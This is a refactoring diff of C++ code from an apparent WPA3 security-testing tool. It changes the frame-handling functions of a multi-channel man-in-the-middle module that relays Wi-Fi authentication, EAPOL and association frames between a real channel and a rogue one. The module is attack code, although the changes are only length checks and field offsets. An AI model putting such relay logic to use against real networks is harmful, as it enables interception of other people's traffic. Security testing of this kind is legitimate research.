@@ -1,21 +1,24 @@
-#include "net_parser/dot11/data.h"
-#include "net_parser/dot11/mgmt.h"
 #include "attacks/DoS_soft/channel_switch/channel_switch.h"
 #include "attacks/mc_mitm/mc_mitm.h"
 #include "attacks/mc_mitm/wifi_util.h"
 #include "logger/error_log.h"
 #include "logger/log.h"
 #include "net_parser/channel_defs.h"
+#include "net_parser/dot11/data.h"
+#include "net_parser/dot11/mgmt.h"
 #include "net_parser/radiotap_defs.h"
 #include "system/hw_capabilities.h"
+
 namespace wpa3_tester {
 using namespace std;
 using namespace chrono;
+
 void McMitm::send_to_real(const frame_raw_t &raw) const { sock_real->send(raw, netconfig.real_channel); }
+
 FrameProcess McMitm::handle_auth_from_client_real(const MacAddr addr1, const frame_raw_t &raw) {
 	if(addr1 != ap.get(SK::mac)) { return CONTINUE; }
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
-	if(raw.size() < rt_len + sizeof(dot11::MgmtHdr) + dot11::AUTH_FIXED_SIZE) { return CONTINUE; }
+	if(raw.size() < rt_len + sizeof(dot11::MgmtHdr) + sizeof(dot11::AuthFixed)) { return CONTINUE; }
 	const auto *h = reinterpret_cast<const dot11::MgmtHdr *>(raw.data() + rt_len);
 	if(h->type() != dot11::TYPE_MGMT || h->subtype() != dot11::MGMT_AUTH) { return CONTINUE; }
 	if(client_state.get_mac() == h->addr2) {
@@ -27,6 +30,7 @@ FrameProcess McMitm::handle_auth_from_client_real(const MacAddr addr1, const fra
 	}
 	return CONTINUE;
 }
+
 FrameProcess McMitm::handle_eapol_real(const MacAddr addr1, const MacAddr addr2, const frame_raw_t &raw) const {
 	if(addr1 == sta.get(SK::mac) && addr2 == ap.get(SK::mac) && is_eapol(raw)) {
 		const auto eapol_msg = get_eapol_msg_num(raw);
@@ -38,6 +42,7 @@ FrameProcess McMitm::handle_eapol_real(const MacAddr addr1, const MacAddr addr2,
 	}
 	return CONTINUE;
 }
+
 void McMitm::handle_from_ap_real(const MacAddr &addr1, const frame_raw_t &raw) {
 	if(client_state.get_mac() != addr1) { return; }
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
@@ -50,7 +55,7 @@ void McMitm::handle_from_ap_real(const MacAddr &addr1, const frame_raw_t &raw) {
 		return;
 	}
 	if(h->type() == dot11::TYPE_MGMT && h->subtype() == dot11::MGMT_AUTH &&
-		raw.size() >= rt_len + sizeof(dot11::MgmtHdr) + dot11::AUTH_FIXED_SIZE) {
+		raw.size() >= rt_len + sizeof(dot11::MgmtHdr) + sizeof(dot11::AuthFixed)) {
 		const uint8_t *p = raw.data() + rt_len + sizeof(dot11::MgmtHdr);
 		const auto alg = static_cast<dot11::AuthAlg>(p[0] | (uint16_t{ p[1] } << 8));
 		const auto seq = static_cast<dot11::AuthSeq>(p[2] | (uint16_t{ p[3] } << 8));
@@ -60,14 +65,17 @@ void McMitm::handle_from_ap_real(const MacAddr &addr1, const frame_raw_t &raw) {
 		}
 	}
 	if(h->type() == dot11::TYPE_MGMT && h->subtype() == dot11::MGMT_ASSOC_RESP &&
-		raw.size() >= rt_len + sizeof(dot11::MgmtHdr) + dot11::ASSOC_RESP_FIXED) {
+		raw.size() >= rt_len + sizeof(dot11::MgmtHdr) + sizeof(dot11::AssocRespFixed)) {
 		const uint8_t *p = raw.data() + rt_len + sizeof(dot11::MgmtHdr);
-		const uint16_t status = p[2] | (uint16_t{ p[3] } << 8);
-		const uint16_t aid = p[4] | (uint16_t{ p[5] } << 8);
+		constexpr size_t status_off = offsetof(dot11::AssocRespFixed, status);
+		constexpr size_t aid_off = offsetof(dot11::AssocRespFixed, aid);
+		const uint16_t status = p[status_off] | (uint16_t{ p[status_off + 1] } << 8);
+		const uint16_t aid = p[aid_off] | (uint16_t{ p[aid_off + 1] } << 8);
 		log(LogLevel::INFO, "Real channel: AssocResp status={} AID={} -> relay", status, aid);
 	}
 	send_to_rogue(raw);
 }
+
 void McMitm::handle_disconnect_real(const frame_raw_t &raw) {
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
 	if(raw.size() < rt_len + sizeof(dot11::MgmtHdr)) { return; }
@@ -76,6 +84,7 @@ void McMitm::handle_disconnect_real(const frame_raw_t &raw) {
 	if(h->subtype() != dot11::MGMT_DEAUTH && h->subtype() != dot11::MGMT_DISASSOC) { return; }
 	client_state.update_state(ClientState::Target_disconnected);
 }
+
 void McMitm::power_mgmt_response_real(const MacAddr addr2, const frame_raw_t &raw) const {
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
 	if(!rt_len || raw.size() < rt_len + sizeof(dot11::FrameControl)) { return; }
@@ -90,6 +99,7 @@ void McMitm::power_mgmt_response_real(const MacAddr addr2, const frame_raw_t &ra
 		display_traffic(raw, "Real channel", " -- Replied to Sleep/Poll");
 	}
 }
+
 void McMitm::handle_rx_real_chan(const frame_raw_t &raw) {
 	if(raw.size() < radiotap::RT_HDR_SIZE) { return; }
 	const uint16_t rt_len = radiotap::get_rt_len(raw);
